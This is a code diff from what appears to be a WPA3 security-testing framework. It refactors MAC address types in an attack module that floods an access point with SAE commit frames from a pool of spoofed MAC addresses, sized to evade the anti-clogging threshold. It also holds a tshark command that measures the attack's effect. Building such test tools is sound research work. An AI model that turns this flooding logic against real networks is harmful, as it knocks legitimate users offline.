@@ -5,6 +5,7 @@
 #include <unistd.h>
 #include "attacks/DoS_hard/cookie_guzzler/capture_commit_values.h"
 #include "attacks/DoS_hard/dos_helpers.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
 #include "config/RunStatus.h"
 #include "ex_program/external_actors/ExternalConn.h"
@@ -22,8 +23,8 @@ using namespace std::filesystem;
 using namespace Tins;
 using namespace chrono;
 namespace wpa3_tester::memory_omnivore {
-static vector<HWAddress<6>> build_mac_pool(RunStatus &rs, const int pool_size, const bool use_connected_stas) {
-	vector<HWAddress<6>> pool;
+static vector<MacAddr> build_mac_pool(RunStatus &rs, const int pool_size, const bool use_connected_stas) {
+	vector<MacAddr> pool;
 	const auto attacker_mac = rs.get_actor("attacker").get(SK::mac);
 	if(use_connected_stas) {
 		pool = dos_helpers::get_connected_stas(rs);
@@ -58,7 +59,7 @@ void run_attack(RunStatus &rs) {
 	const bool use_conn_stas = att_cfg.at("use_connected_stas").get<bool>();
 	const string ap_ssid = hostapd::get_ssid(rs, "ap");
 	const string ssid = ap_ssid.empty() ? hostapd::get_ssid(rs, "client") : ap_ssid;
-	const HWAddress<6> ap_mac = ap.get(SK::mac);
+	const MacAddr ap_mac = ap.get(SK::mac);
 	const ActorPtr gc = rs.get_actor("get_commit");
 	auto sae_per_group = random_dh
 		? cookie_guzzler::get_commit_values_all_groups(rs, attacker.get(SK::iface), ap_mac)
@@ -76,7 +77,7 @@ void run_attack(RunStatus &rs) {
 	ranges::sort(available_groups);
 	// Pool size must stay strictly below ACM threshold
 	const int pool_size = max(1, acm_threshold - 1);
-	const vector<HWAddress<6>> mac_pool = build_mac_pool(rs, pool_size, use_conn_stas);
+	const vector<MacAddr> mac_pool = build_mac_pool(rs, pool_size, use_conn_stas);
 	auto [fd, sock_addr] = bl0ck_attack::get_unblocking_socket(attacker.get(SK::iface));
 	rs.start_observers();
 	log(LogLevel::INFO, "Attack started with {} group(s), pool_size={}", available_groups.size(), pool_size);
@@ -128,7 +129,7 @@ void stats_attack(const RunStatus &rs) {
 	// Non-zero means the AP is processing commits; zero means frames were dropped.
 	const auto pcap = observer::get_observer_folder(rs, "tshark") / "attacker_capture.pcap";
 	if(exists(pcap)) {
-		const HWAddress<6> ap_mac = rs.get_actor("ap").get(SK::mac);
+		const MacAddr ap_mac = rs.get_actor("ap").get(SK::mac);
 		const string cmd = "tshark -r " + pcap.string() +
 			" -Y 'wlan.fc.type_subtype==11 && wlan.sa==" + ap_mac.to_string() + "'"
 			" -T fields -e frame.number 2>/dev/null | wc -l";
